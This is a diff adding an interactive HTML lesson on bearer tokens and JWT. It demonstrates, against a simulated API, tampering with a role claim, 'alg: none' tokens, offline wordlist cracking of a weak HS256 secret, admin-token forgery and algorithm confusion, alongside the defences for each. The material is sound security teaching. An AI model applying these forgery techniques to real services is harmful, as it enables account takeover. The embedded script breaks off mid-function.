@@ -1,0 +1,981 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Bearer Tokens and JWT</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=IBM+Plex+Mono:wght@400;500;600&family=IBM+Plex+Sans:wght@400;500;600&family=IBM+Plex+Sans+Condensed:wght@600&display=swap" rel="stylesheet">
+<style>
+/* Layout idea: a token workbench. Step through the wire, mint a real HS256 token with
+   WebCrypto, decode it, attack the verifier, then see what statelessness costs. */
+:root {
+  --paper: #f3f5f8; --panel: #ffffff; --ink: #17233a; --muted: #5d6b82; --line: #cfd6e2;
+  --cred: #b45f06; --cred-bg: #fdf0dc;
+  --hdr: #b0157a; --hdr-bg: #fbe6f3;
+  --pay: #5b3fb0; --pay-bg: #ece7fb;
+  --sig: #0369a1; --sig-bg: #e0f0fa;
+  --danger: #b3261e; --danger-bg: #fbe9e7;
+  --safe: #0f766e; --safe-bg: #dff3f0;
+  --display: "IBM Plex Sans Condensed", "Arial Narrow", sans-serif;
+  --body: "IBM Plex Sans", system-ui, -apple-system, "Segoe UI", sans-serif;
+  --mono: "IBM Plex Mono", ui-monospace, Menlo, Consolas, monospace;
+}
+@media (prefers-color-scheme: dark) {
+  :root:not([data-theme="light"]) {
+    color-scheme: dark;
+    --paper: #0f1624; --panel: #18212f; --ink: #e6ebf3; --muted: #95a3b8; --line: #2c394d;
+    --cred: #f0b35a; --cred-bg: #3a2c12; --hdr: #f48fcf; --hdr-bg: #3a1830;
+    --pay: #b9a4ff; --pay-bg: #2a2147; --sig: #7cc8f2; --sig-bg: #10293a;
+    --danger: #ff8a80; --danger-bg: #3b1c1a; --safe: #5fd0c2; --safe-bg: #12322f;
+  }
+}
+:root[data-theme="dark"] {
+  color-scheme: dark;
+  --paper: #0f1624; --panel: #18212f; --ink: #e6ebf3; --muted: #95a3b8; --line: #2c394d;
+  --cred: #f0b35a; --cred-bg: #3a2c12; --hdr: #f48fcf; --hdr-bg: #3a1830;
+  --pay: #b9a4ff; --pay-bg: #2a2147; --sig: #7cc8f2; --sig-bg: #10293a;
+  --danger: #ff8a80; --danger-bg: #3b1c1a; --safe: #5fd0c2; --safe-bg: #12322f;
+}
+* { box-sizing: border-box; }
+html, body { margin: 0; }
+body { background: var(--paper); color: var(--ink); font-family: var(--body); font-size: 16px; line-height: 1.5; }
+main { max-width: 900px; margin: 0 auto; padding: 28px 16px 56px; display: flex; flex-direction: column; gap: 28px; }
+h1, h2, h3 { font-family: var(--display); font-weight: 600; margin: 0; text-wrap: balance; letter-spacing: .01em; }
+h1 { font-size: 2.1rem; line-height: 1.1; }
+h2 { font-size: 1.25rem; }
+h3 { font-size: 1rem; }
+p { margin: 0; }
+.lede { color: var(--muted); max-width: 64ch; margin-top: 6px; }
+code, pre, .mono { font-family: var(--mono); }
+code { overflow-wrap: anywhere; }
+.cred { color: var(--cred); background: var(--cred-bg); padding: 0 .25em; border-radius: 3px; font-family: var(--mono); }
+.p-h { color: var(--hdr); }
+.p-p { color: var(--pay); }
+.p-s { color: var(--sig); }
+.chip-h { color: var(--hdr); background: var(--hdr-bg); padding: 0 .25em; border-radius: 3px; font-family: var(--mono); }
+.chip-p { color: var(--pay); background: var(--pay-bg); padding: 0 .25em; border-radius: 3px; font-family: var(--mono); }
+.chip-s { color: var(--sig); background: var(--sig-bg); padding: 0 .25em; border-radius: 3px; font-family: var(--mono); }
+.tok { font: 500 .8rem var(--mono); line-height: 1.55; overflow-wrap: anywhere; word-break: break-all; padding: 10px; border-radius: 8px; background: var(--paper); border: 1px solid var(--line); }
+.tok .p-h, .tok .p-p, .tok .p-s { font-weight: 600; }
+.sr { position: absolute; width: 1px; height: 1px; overflow: hidden; clip: rect(0 0 0 0); white-space: nowrap; }
+section { display: flex; flex-direction: column; gap: 12px; }
+.panel { background: var(--panel); border: 1px solid var(--line); border-radius: 10px; padding: 16px; }
+.note { font-size: .88rem; color: var(--muted); }
+.tag { font-size: .7rem; text-transform: uppercase; letter-spacing: .08em; color: var(--muted); }
+
+.diagram { overflow-x: auto; }
+svg { display: block; width: 100%; min-width: 520px; height: auto; }
+.node { fill: var(--panel); stroke: var(--ink); stroke-width: 1.5; }
+.node-title { font: 600 15px var(--display); fill: var(--ink); }
+.node-sub { font: 400 11px var(--mono); fill: var(--muted); }
+.wire { stroke: var(--ink); stroke-width: 2; }
+.keybox { fill: var(--cred-bg); stroke: var(--cred); stroke-width: 1.2; }
+.keytext { font: 500 10px var(--mono); fill: var(--cred); }
+.nostore { fill: none; stroke: var(--muted); stroke-width: 1.2; stroke-dasharray: 4 3; }
+.nostore-text { font: 500 10px var(--mono); fill: var(--muted); }
+.memo { fill: var(--paper); stroke: var(--line); stroke-width: 1.2; }
+.memo-title { font: 600 12px var(--display); fill: var(--muted); }
+.memo-text { font: 500 12px var(--mono); fill: var(--ink); }
+.pkt rect { fill: var(--panel); stroke: var(--ink); stroke-width: 1.5; }
+.pkt.tokn rect { fill: var(--sig-bg); stroke: var(--sig); }
+.pkt.good rect { fill: var(--safe-bg); stroke: var(--safe); }
+.pkt.bad rect { fill: var(--danger-bg); stroke: var(--danger); }
+.pkt text { font: 600 11px var(--mono); fill: var(--ink); }
+.arrow { fill: var(--muted); font: 500 11px var(--mono); }
+
+.steps { display: flex; flex-wrap: wrap; gap: 8px; }
+.steps button { font: 500 .85rem var(--body); padding: 7px 12px; border-radius: 999px; cursor: pointer;
+  border: 1px solid var(--line); background: var(--panel); color: var(--ink); }
+.steps button[aria-current="step"] { background: var(--ink); color: var(--paper); border-color: var(--ink); }
+.step-body { display: grid; grid-template-columns: 1fr 1.25fr; gap: 14px; align-items: start; }
+.step-body p { max-width: 46ch; }
+pre { margin: 0; padding: 12px; border-radius: 8px; background: var(--paper); border: 1px solid var(--line);
+  font-size: .78rem; line-height: 1.55; overflow-x: auto; white-space: pre; }
+pre.wrap { white-space: pre-wrap; overflow-wrap: anywhere; }
+.nav, .row { display: flex; gap: 8px; flex-wrap: wrap; align-items: center; }
+.btn, .nav button { font: 600 .88rem var(--body); padding: 8px 14px; border-radius: 8px; cursor: pointer;
+  border: 1px solid var(--ink); background: var(--ink); color: var(--paper); }
+.btn.ghost, .nav button.ghost { background: transparent; color: var(--ink); }
+.btn.danger { background: var(--danger); border-color: var(--danger); color: var(--panel); }
+.btn:disabled, .nav button:disabled { opacity: .35; cursor: default; }
+.seg { display: inline-flex; border: 1px solid var(--line); border-radius: 8px; overflow: hidden; background: var(--panel); flex-wrap: wrap; }
+.seg button { font: 500 .82rem var(--body); padding: 7px 12px; border: 0; background: transparent; color: var(--muted); cursor: pointer; }
+.seg button[aria-pressed="true"] { background: var(--ink); color: var(--paper); }
+.toggle[aria-pressed="true"] { background: var(--ink); color: var(--paper); }
+button:focus-visible, input:focus-visible, textarea:focus-visible { outline: 2px solid var(--cred); outline-offset: 2px; }
+
+.bench { display: grid; grid-template-columns: 1fr 1fr; gap: 14px; align-items: start; }
+.bench > .panel { display: flex; flex-direction: column; gap: 12px; min-width: 0; }
+.fields { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; }
+label { display: flex; flex-direction: column; gap: 4px; font-size: .8rem; color: var(--muted); min-width: 0; }
+label .hint { font: 400 .72rem var(--mono); color: var(--muted); overflow-wrap: anywhere; }
+input, textarea { font: 500 .9rem var(--mono); padding: 8px 10px; border-radius: 8px; width: 100%; min-width: 0;
+  border: 1px solid var(--line); background: var(--paper); color: var(--ink); }
+textarea { resize: vertical; line-height: 1.45; }
+#hdr { color: var(--hdr); }
+.claims input { color: var(--pay); }
+#secret { color: var(--cred); }
+.chain { display: flex; flex-direction: column; gap: 8px; }
+.chain .step { display: flex; flex-direction: column; gap: 2px; min-width: 0; }
+.chain .val { font: 500 .8rem var(--mono); overflow-wrap: anywhere; word-break: break-all; }
+.chain .down { color: var(--muted); font: 500 .76rem var(--mono); overflow-wrap: anywhere; }
+.err { font: 600 .85rem var(--body); color: var(--danger); background: var(--danger-bg); padding: 8px 10px; border-radius: 8px; }
+.warn { font: 500 .85rem var(--body); color: var(--cred); background: var(--cred-bg); padding: 8px 10px; border-radius: 8px; }
+.dec { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; }
+.dec > div { display: flex; flex-direction: column; gap: 4px; min-width: 0; }
+
+.attacker { border-color: var(--danger); }
+.attacker h3 { color: var(--danger); }
+.trace { margin: 0; padding: 0; list-style: none; display: flex; flex-direction: column; gap: 4px; font-size: .86rem; }
+.trace li { display: grid; grid-template-columns: 1.2em 1fr; gap: 4px; overflow-wrap: anywhere; }
+.trace li.ok > span:first-child { color: var(--safe); font-weight: 600; }
+.trace li.bad > span:first-child { color: var(--danger); font-weight: 600; }
+.trace li.bad { color: var(--danger); }
+.result { font: 600 .9rem var(--body); padding: 8px 10px; border-radius: 8px; }
+.result.ok { color: var(--safe); background: var(--safe-bg); }
+.result.bad { color: var(--danger); background: var(--danger-bg); }
+.guess { font: 500 .85rem var(--mono); min-height: 2.6em; padding: 8px 10px; border-radius: 8px;
+  background: var(--paper); border: 1px solid var(--line); overflow-wrap: anywhere; }
+
+.lab { display: grid; grid-template-columns: repeat(4, 1fr); gap: 10px; }
+.pair { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; }
+.box { border: 1.5px solid var(--ink); border-radius: 10px; padding: 12px; background: var(--panel); display: flex; flex-direction: column; gap: 6px; min-width: 0; transition: box-shadow .2s; }
+.box.hot { box-shadow: 0 0 0 3px var(--safe); }
+.box.hot.fail { box-shadow: 0 0 0 3px var(--danger); }
+.box .sub { font: 400 .72rem var(--mono); color: var(--muted); overflow-wrap: anywhere; }
+.jar { font: 500 .8rem var(--mono); padding: 8px; border-radius: 6px; background: var(--paper); border: 1px dashed var(--line); min-height: 2.6em; overflow-wrap: anywhere; }
+.lb { text-align: center; font: 600 .8rem var(--mono); color: var(--muted); padding: 6px; border: 1px dashed var(--line); border-radius: 8px; }
+.log { display: flex; flex-direction: column; gap: 8px; }
+.entry { display: grid; grid-template-columns: auto 1fr; gap: 10px; align-items: start; padding: 10px; border-radius: 8px; border: 1px solid var(--line); background: var(--panel); }
+.pill { font: 600 .72rem var(--mono); padding: 3px 8px; border-radius: 999px; white-space: nowrap; }
+.pill.ok { color: var(--safe); background: var(--safe-bg); }
+.pill.bad { color: var(--danger); background: var(--danger-bg); }
+.pill.info { color: var(--sig); background: var(--sig-bg); }
+.entry p { font-size: .9rem; }
+.entry pre { margin: 6px 0 0; padding: 0; border: 0; background: none; font-size: .74rem; line-height: 1.5; white-space: pre-wrap; overflow-wrap: anywhere; color: var(--muted); }
+
+table { width: 100%; border-collapse: collapse; font-size: .86rem; }
+th, td { text-align: left; padding: 8px; border-bottom: 1px solid var(--line); vertical-align: top; }
+th { color: var(--muted); font-weight: 500; font-size: .78rem; }
+.table-wrap { overflow-x: auto; }
+
+.facts { display: grid; grid-template-columns: repeat(3, 1fr); gap: 12px; }
+.facts .panel { display: flex; flex-direction: column; gap: 6px; }
+.facts p { font-size: .92rem; color: var(--muted); }
+.next { display: flex; flex-wrap: wrap; gap: 6px 10px; align-items: center; font: 500 .85rem var(--mono); }
+.next span { padding: 4px 10px; border: 1px solid var(--line); border-radius: 6px; background: var(--panel); }
+.next span.here { border-color: var(--pay); background: var(--pay-bg); }
+.next i { font-style: normal; color: var(--muted); }
+@media (max-width: 760px) {
+  .bench, .step-body, .dec { grid-template-columns: 1fr; }
+  .lab { grid-template-columns: 1fr 1fr; }
+}
+@media (max-width: 680px) {
+  h1 { font-size: 1.7rem; }
+  .facts { grid-template-columns: 1fr; }
+}
+@media (max-width: 460px) { .pair, .fields, .lab { grid-template-columns: 1fr; } }
+@media (prefers-reduced-motion: reduce) { .box { transition: none; } }
+</style>
+<link rel="stylesheet" href="../assets/learn-prompt.css">
+</head>
+<body>
+<main>
+  <header>
+    <a href="./" style="display:inline-block;margin-bottom:10px;font:500 .85rem var(--mono);color:var(--muted);text-decoration:none">← Authentication</a>
+    <h1>Bearer Tokens and JWT</h1>
+    <p class="lede">With sessions, the server remembers you. With a bearer token, it doesn't. At login the server hands the client a signed token that says who you are and when it expires. The client sends it on every request, and any server that holds the key can check the signature without looking anything up. Whoever <em>bears</em> the token gets in. A JWT is the usual format: <span class="chip-h">header</span>.<span class="chip-p">payload</span>.<span class="chip-s">signature</span>.</p>
+  </header>
+
+  <section aria-labelledby="h-wire">
+    <h2 id="h-wire">On the wire</h2>
+    <div class="panel diagram">
+      <svg viewBox="0 0 720 250" role="img" aria-labelledby="svg-t">
+        <title id="svg-t">A client and an API exchanging a token. The API holds a signing key and has no session store.</title>
+        <line class="wire" x1="190" y1="100" x2="530" y2="100"/>
+        <rect class="node" x="30" y="50" width="160" height="100" rx="10"/>
+        <text class="node-title" x="110" y="92" text-anchor="middle">Client</text>
+        <text class="node-sub" x="110" y="112" text-anchor="middle">browser, app or script</text>
+        <rect class="node" x="530" y="30" width="160" height="150" rx="10"/>
+        <text class="node-title" x="610" y="62" text-anchor="middle">API</text>
+        <text class="node-sub" x="610" y="80" text-anchor="middle">api.example.com</text>
+        <rect class="keybox" x="546" y="92" width="128" height="30" rx="6"/>
+        <text class="keytext" x="610" y="111" text-anchor="middle">signing key (config)</text>
+        <rect class="nostore" x="546" y="132" width="128" height="34" rx="6"/>
+        <text class="nostore-text" x="610" y="146" text-anchor="middle">session store:</text>
+        <text class="nostore-text" x="610" y="159" text-anchor="middle">none</text>
+        <text id="dir" class="arrow" x="360" y="62" text-anchor="middle">request →</text>
+        <g id="pkt" class="pkt" transform="translate(455 0)">
+          <rect x="-82" y="85" width="164" height="30" rx="6"/>
+          <text id="pkt-label" x="0" y="104" text-anchor="middle">POST /login</text>
+        </g>
+        <rect class="memo" x="190" y="186" width="340" height="56" rx="8"/>
+        <text class="memo-title" x="204" y="206">WHAT THE API LOOKED UP</text>
+        <text id="memo-1" class="memo-text" x="204" y="228"></text>
+      </svg>
+    </div>
+    <div class="steps" id="steps" role="group" aria-label="Steps"></div>
+    <div class="panel step-body">
+      <p id="step-text"></p>
+      <pre id="step-msg" class="wrap" aria-label="HTTP message for this step"></pre>
+    </div>
+    <div class="nav">
+      <button type="button" class="ghost" id="prev">Back</button>
+      <button type="button" id="next">Next step</button>
+    </div>
+  </section>
+
+  <section aria-labelledby="h-bench">
+    <h2 id="h-bench">Build a real JWT</h2>
+    <p class="note">This runs real HS256 in your browser with WebCrypto. Nothing leaves the page. Edit anything and the token rebuilds.</p>
+    <div class="bench">
+      <div class="panel">
+        <label for="hdr">Header (JSON)<textarea id="hdr" rows="4" spellcheck="false" autocapitalize="off"></textarea></label>
+        <div class="fields claims" role="group" aria-label="Payload claims">
+          <label for="c-sub">sub · subject (user ID)<input id="c-sub" autocomplete="off" autocapitalize="off" spellcheck="false"></label>
+          <label for="c-name">name<input id="c-name" autocomplete="off" spellcheck="false"></label>
+          <label for="c-role">role · custom claim<input id="c-role" autocomplete="off" autocapitalize="off" spellcheck="false"></label>
+          <label for="c-iss">iss · issuer<input id="c-iss" autocomplete="off" autocapitalize="off" spellcheck="false"></label>
+          <label for="c-aud">aud · audience<input id="c-aud" autocomplete="off" autocapitalize="off" spellcheck="false"></label>
+          <span></span>
+          <label for="c-iat">iat · issued at (Unix s)<input id="c-iat" inputmode="numeric" autocomplete="off"><span class="hint" id="iat-h"></span></label>
+          <label for="c-exp">exp · expires (Unix s)<input id="c-exp" inputmode="numeric" autocomplete="off"><span class="hint" id="exp-h"></span></label>
+        </div>
+        <label for="secret">Secret key (the API knows it too)<input id="secret" autocomplete="off" autocapitalize="off" spellcheck="false"></label>
+        <div class="row">
+          <button type="button" class="btn ghost" id="b-now">Reset times: now, +15 min</button>
+          <button type="button" class="btn ghost" id="b-strong">Strong random secret</button>
+          <button type="button" class="btn ghost" id="b-weak">Weak secret</button>
+        </div>
+      </div>
+      <div class="panel chain" aria-live="polite">
+        <div id="bench-err" class="err" hidden></div>
+        <div id="bench-warn" class="warn" hidden></div>
+        <div class="step"><span class="tag">header JSON → base64url</span><span class="val" id="o-hj"></span><span class="val"><span class="chip-h" id="o-hb"></span></span></div>
+        <div class="step"><span class="tag">payload JSON → base64url</span><span class="val" id="o-pj"></span><span class="val"><span class="chip-p" id="o-pb"></span></span></div>
+        <span class="down">↓ signature = HMAC-SHA256(<span class="cred">secret</span>, header + "." + payload)</span>
+        <div class="step"><span class="tag">HMAC output (32 bytes, hex)</span><span class="val" id="o-hex"></span></div>
+        <div class="step"><span class="tag">signature → base64url</span><span class="val"><span class="chip-s" id="o-sb"></span></span></div>
+        <div class="step"><span class="tag">the token</span><div class="tok" id="o-tok"></div></div>
+      </div>
+    </div>
+
+    <div class="panel" style="display:flex;flex-direction:column;gap:10px">
+      <h3>Decode any token</h3>
+      <p class="note">Paste any JWT. No key needed: the header and payload are just base64url, the same idea as Basic's Base64. That is <strong>encoding, not encryption</strong>. Anyone holding the token can read every claim, so never put secrets in it. Decoding is not verifying, either: this box cannot tell a genuine token from a forged one.</p>
+      <label for="dec-in">Token<textarea id="dec-in" rows="3" spellcheck="false" autocapitalize="off"></textarea></label>
+      <div class="row"><button type="button" class="btn ghost" id="b-load">Load the token from the bench</button></div>
+      <div id="dec-err" class="err" hidden></div>
+      <div class="dec" id="dec-out" aria-live="polite">
+        <div><span class="tag">header</span><pre id="dec-h" class="wrap p-h"></pre></div>
+        <div><span class="tag">payload</span><pre id="dec-p" class="wrap p-p"></pre></div>
+      </div>
+      <p class="note" id="dec-note"></p>
+    </div>
+  </section>
+
+  <section aria-labelledby="h-attack">
+    <h2 id="h-attack">Attack the verifier</h2>
+    <p class="note">The API below uses the secret from the bench and expects <code>iss</code> <code>https://auth.example.com</code> and <code>aud</code> <code>api.example.com</code>. A correct verifier pins the algorithm it expects instead of trusting the header, recomputes the signature with its own key, then checks <code>exp</code>, <code>iss</code> and <code>aud</code>.</p>
+    <div class="bench">
+      <div class="panel">
+        <h3>Send a token to the API</h3>
+        <div class="row">
+          <button type="button" class="btn" id="v-good">Genuine token</button>
+          <button type="button" class="btn danger" id="v-tamper">Change role to admin, keep the signature</button>
+          <button type="button" class="btn danger" id="v-none">Send alg: "none"</button>
+          <button type="button" class="btn ghost" id="v-old">Expired token</button>
+        </div>
+        <div aria-live="polite" style="display:flex;flex-direction:column;gap:10px">
+          <p class="note" id="v-what">Pick a token to send.</p>
+          <div class="tok" id="v-tok" hidden></div>
+          <ol class="trace" id="v-trace"></ol>
+          <div class="result" id="v-res" hidden></div>
+          <pre id="v-http" class="wrap" hidden></pre>
+        </div>
+      </div>
+      <div class="panel attacker">
+        <h3>Crack a weak secret offline</h3>
+        <p class="note">One captured token is enough. The attacker guesses secrets, computes HMAC-SHA256 over header.payload, and compares with the signature. No server involved, no lockout. It is the Digest offline attack again. Tools such as hashcat do this at billions of guesses per second.</p>
+        <div class="guess" id="guess" aria-live="polite">Ready to try a 24-word list against the bench token.</div>
+        <div class="result" id="crack-res" hidden></div>
+        <div class="row">
+          <button type="button" class="btn danger" id="b-crack">Run wordlist</button>
+          <button type="button" class="btn ghost" id="b-forge" disabled>Forge an admin token with it</button>
+        </div>
+        <div aria-live="polite" style="display:flex;flex-direction:column;gap:8px">
+          <div class="tok" id="forge-tok" hidden></div>
+          <div class="result" id="forge-res" hidden></div>
+        </div>
+        <p class="note">Click “Strong random secret” in the bench and run it again. An HS256 key should be at least 256 random bits (RFC 7518), not a word.</p>
+      </div>
+    </div>
+  </section>
+
+  <section aria-labelledby="h-state">
+    <h2 id="h-state">Stateless: two servers, no shared store</h2>
+    <p class="note">On the Sessions page, a second server behind the load balancer rejected every other request until both servers shared Redis. Here the token carries the claims, and each server checks it with the key from its own config. Nothing to share, nothing to look up.</p>
+    <div class="panel" style="display:flex;flex-direction:column;gap:10px">
+      <div class="row">
+        <button type="button" class="btn" id="lb-send">Send GET /reports</button>
+        <button type="button" class="btn ghost" id="lb-reset">Reset</button>
+      </div>
+      <div class="lb">load balancer · round robin · next request → <span id="lb-next">A</span></div>
+      <div class="pair">
+        <div class="box" id="srv-A"><h3>Server A</h3><span class="sub">key: from config</span><span class="sub">session store: none</span><span class="sub" id="cnt-A">verified 0 · lookups 0</span></div>
+        <div class="box" id="srv-B"><h3>Server B</h3><span class="sub">key: from config</span><span class="sub">session store: none</span><span class="sub" id="cnt-B">verified 0 · lookups 0</span></div>
+      </div>
+      <p class="note">The catch: with HS256 every server that verifies also holds a key that can <em>mint</em> tokens. Public-key signing, further down, fixes that.</p>
+    </div>
+    <div class="log" id="lb-log" aria-live="polite"></div>
+  </section>
+
+  <section aria-labelledby="h-trade">
+    <h2 id="h-trade">The catch: you cannot take it back</h2>
+    <p class="note">No server record means nothing to delete. Logging out only throws away the client's copy. A stolen copy keeps working until <code>exp</code>. Here a token was issued at t = 0 with a 15-minute lifetime, and an attacker copied it at once.</p>
+    <div class="panel" style="display:flex;flex-direction:column;gap:10px">
+      <div class="row">
+        <button type="button" class="btn" id="r-logout">Alice logs out</button>
+        <button type="button" class="btn danger" id="r-use">Attacker calls the API</button>
+        <button type="button" class="btn ghost" id="r-tick">+5 minutes</button>
+        <button type="button" class="btn ghost toggle" id="r-deny" aria-pressed="false">Denylist</button>
+        <button type="button" class="btn ghost" id="r-reset">Reset</button>
+      </div>
+      <div class="lab">
+        <div class="box"><h3>Alice's browser</h3><span class="tag">localStorage</span><div class="jar" id="r-browser"></div></div>
+        <div class="box attacker"><h3>Attacker</h3><span class="tag">copied token</span><div class="jar" id="r-stolen"></div></div>
+        <div class="box"><h3>Clock</h3><span class="tag">token exp at 15 min</span><div class="jar" id="r-clock"></div></div>
+        <div class="box"><h3>Denylist</h3><span class="tag">shared store, e.g. Redis</span><div class="jar" id="r-list"></div></div>
+      </div>
+    </div>
+    <div class="log" id="r-log" aria-live="polite"></div>
+
+    <div class="bench">
+      <div class="panel">
+        <h3>Short access tokens, plus a refresh token</h3>
+        <p class="note">Keep the access token short-lived (5 to 15 minutes), so a stolen one dies quickly. Alongside it, issue a longer-lived refresh token that is sent only to the token endpoint. When the access token expires, the client trades the refresh token for a new one. The server checks the refresh token against its own records, so it can revoke it. That is state again, but only once every few minutes, not on every request.</p>
+        <pre class="wrap">POST /token HTTP/1.1
+Host: auth.example.com
+Content-Type: application/x-www-form-urlencoded
+
+grant_type=refresh_token&amp;refresh_token=8xLOxBtZp8...
+
+HTTP/1.1 200 OK
+Cache-Control: no-store
+
+{"access_token":"eyJ...","token_type":"Bearer",
+ "expires_in":900,"refresh_token":"tGzv3JOkF0..."}</pre>
+        <p class="note">A denylist (above) is the other fix: put the token's <code>jti</code> (JWT ID) in a shared store until it expires, and check it on every request. It works, but that per-request lookup is exactly the shared state you left Sessions to avoid.</p>
+      </div>
+      <div class="panel">
+        <h3>Where the browser keeps it</h3>
+        <div class="seg" role="group" aria-label="Token storage">
+          <button type="button" data-store="ls" aria-pressed="true">localStorage</button>
+          <button type="button" data-store="ck" aria-pressed="false">HttpOnly cookie</button>
+        </div>
+        <div class="row">
+          <button type="button" class="btn danger" id="s-xss">Injected script runs (XSS)</button>
+          <button type="button" class="btn danger" id="s-csrf">Other site posts a form (CSRF)</button>
+        </div>
+        <div aria-live="polite" style="display:flex;flex-direction:column;gap:8px">
+          <div class="result" id="s-res" hidden></div>
+          <pre id="s-msg" class="wrap" hidden></pre>
+        </div>
+        <p class="note">Neither is free. localStorage is open to any script on the page. An HttpOnly cookie hides the token from scripts, but the browser sends it automatically, so you need CSRF protection.</p>
+      </div>
+    </div>
+  </section>
+
+  <section aria-labelledby="h-rsa">
+    <h2 id="h-rsa">Public-key signing: RS256 and JWKS</h2>
+    <p class="note">With RS256 the issuer signs with a <strong>private key</strong> that never leaves it. Anyone can verify with the matching <strong>public key</strong>, published as a JSON Web Key Set (JWKS). The API can check tokens but can never mint one. This is how Entra ID tokens work: the API fetches the tenant's keys from <code>https://login.microsoftonline.com/{tenant}/discovery/v2.0/keys</code> (the <code>jwks_uri</code> in its OpenID configuration document) and picks the key whose <code>kid</code> matches the token header. Keys rotate, so cache them and refetch on an unknown <code>kid</code>. The next page, OAuth + OIDC, is about how you get such a token.</p>
+    <div class="bench">
+      <div class="panel">
+        <h3>Issuer: login.microsoftonline.com (simulated)</h3>
+        <span class="tag">private key</span>
+        <div class="jar" id="rs-priv">generating a 2048-bit RSA key pair…</div>
+        <span class="tag">signed access token</span>
+        <div class="tok" id="rs-tok"></div>
+        <div class="row">
+          <button type="button" class="btn ghost" id="rs-new">New key pair and token</button>
+        </div>
+      </div>
+      <div class="panel">
+        <h3>API: reports.example.com</h3>
+        <span class="tag">cached JWKS (public keys only)</span>
+        <pre id="rs-jwks" class="wrap"></pre>
+        <div class="row">
+          <button type="button" class="btn" id="rs-verify">Verify with the public key</button>
+          <button type="button" class="btn danger" id="rs-tamper">Tamper, then verify</button>
+        </div>
+        <div aria-live="polite" style="display:flex;flex-direction:column;gap:8px">
+          <ol class="trace" id="rs-trace"></ol>
+          <div class="result" id="rs-res" hidden></div>
+        </div>
+      </div>
+    </div>
+    <p class="note">Pin RS256 for this issuer, too. If a verifier lets the header switch the algorithm to HS256, an attacker can sign a token with HMAC using the public key as the secret, and a naive library will accept it (algorithm confusion).</p>
+  </section>
+
+  <section aria-labelledby="h-facts">
+    <h2 id="h-facts">Three things to remember</h2>
+    <div class="facts">
+      <div class="panel"><h3>Encoded, not encrypted</h3><p>The payload is base64url. Anyone holding the token can read every claim without a key, so never put secrets in it.</p></div>
+      <div class="panel"><h3>The signature is the security</h3><p>The verifier pins the algorithm, recomputes the signature with its key, and checks <code>exp</code>, <code>iss</code> and <code>aud</code>. A weak HS256 secret lets anyone forge tokens. RS256 lets verifiers check without being able to sign.</p></div>
+      <div class="panel"><h3>Stateless means no take-backs</h3><p>No lookup, so any server can verify. But logout cannot revoke it, and a stolen token works until <code>exp</code>. Hence short access tokens and refresh tokens.</p></div>
+    </div>
+    <div class="next" aria-label="Where bearer tokens sit in the learning path">
+      <span>Basic</span><i>→</i><span>Digest</span><i>→</i><span>Sessions + cookies</span><i>→</i><span class="here">Bearer tokens / JWT</span><i>→</i><span>OAuth + OIDC</span><i>→</i><span>SAML</span><i>→</i><span>STS + roles</span><i>→</i><span>SigV4</span><i>→</i><span>IAM policy</span><i>→</i><span>Entra ID → AWS</span>
+    </div>
+  </section>
+</main>
+
+<script>
+(function () {
+  var $ = function (id) { return document.getElementById(id); };
+  var reduce = window.matchMedia && window.matchMedia('(prefers-reduced-motion: reduce)').matches;
+  var enc = new TextEncoder();
+  var subtle = window.crypto && crypto.subtle;
+  var ISS = 'https://auth.example.com', AUD = 'api.example.com';
+  var WEAK = 'your-256-bit-secret';
+
+  function esc(s) { return String(s).replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;').replace(/"/g, '&quot;'); }
+  function clip(s, n) { s = String(s); return s.length > n ? s.slice(0, n - 1) + '…' : s; }
+  function nowS() { return Math.floor(Date.now() / 1000); }
+  function iso(n) { var d = new Date(n * 1000); return isNaN(d) ? '?' : d.toISOString().replace('.000Z', 'Z'); }
+  function rel(n) {
+    var d = n - nowS(), m = Math.round(Math.abs(d) / 60);
+    return d >= 0 ? 'in ' + m + ' min' : m + ' min ago';
+  }
+  function show(id, on) { $(id).hidden = !on; }
+
+  // base64url (RFC 4648 §5, no padding)
+  function b64u(bytes) {
+    var s = '';
+    for (var i = 0; i < bytes.length; i++) s += String.fromCharCode(bytes[i]);
+    return btoa(s).replace(/\+/g, '-').replace(/\//g, '_').replace(/=+$/, '');
+  }
+  function b64uStr(str) { return b64u(enc.encode(str)); }
+  function unb64u(s) {
+    if (!/^[A-Za-z0-9_-]*$/.test(s)) throw new Error('not base64url');
+    s = s.replace(/-/g, '+').replace(/_/g, '/');
+    while (s.length % 4) s += '=';
+    var bin = atob(s), out = new Uint8Array(bin.length);
+    for (var i = 0; i < bin.length; i++) out[i] = bin.charCodeAt(i);
+    return out;
+  }
+  function unb64uStr(s) { return new TextDecoder('utf-8', { fatal: true }).decode(unb64u(s)); }
+  function hex(bytes) { var s = ''; for (var i = 0; i < bytes.length; i++) s += ('0' + bytes[i].toString(16)).slice(-2); return s; }
+  function rand(n) { var a = new Uint8Array(n); crypto.getRandomValues(a); return a; }
+
+  async function hmac(secret, data) {
+    if (!subtle) throw new Error('nocrypto');
+    if (!secret) throw new Error('nosecret');
+    var key = await subtle.importKey('raw', enc.encode(secret), { name: 'HMAC', hash: 'SHA-256' }, false, ['sign']);
+    return new Uint8Array(await subtle.sign('HMAC', key, enc.encode(data)));
+  }
+  async function signHS(headerObj, payloadObj, secret) {
+    var hb = b64uStr(JSON.stringify(headerObj)), pb = b64uStr(JSON.stringify(payloadObj));
+    return hb + '.' + pb + '.' + b64u(await hmac(secret, hb + '.' + pb));
+  }
+  function color(t) {
+    var p = String(t).split('.');
+    if (p.length !== 3) return esc(t);
+    return '<span class="p-h">' + esc(p[0]) + '</span>.<span class="p-p">' + esc(p[1]) + '</span>.<span class="p-s">' + esc(p[2]) + '</span>';
+  }
+  function traceHtml(checks) {
+    return checks.map(function (c) {
+      return '<li class="' + (c.ok ? 'ok' : 'bad') + '"><span aria-hidden="true">' + (c.ok ? '✓' : '✗') + '</span><span><span class="sr">' +
+        (c.ok ? 'passed: ' : 'failed: ') + '</span>' + esc(c.text) + '</span></li>';
+    }).join('');
+  }
+  function httpFor(r) {
+    return r.ok ? 'HTTP/1.1 200 OK\nContent-Type: application/json\n\n{"reports":[...]}'
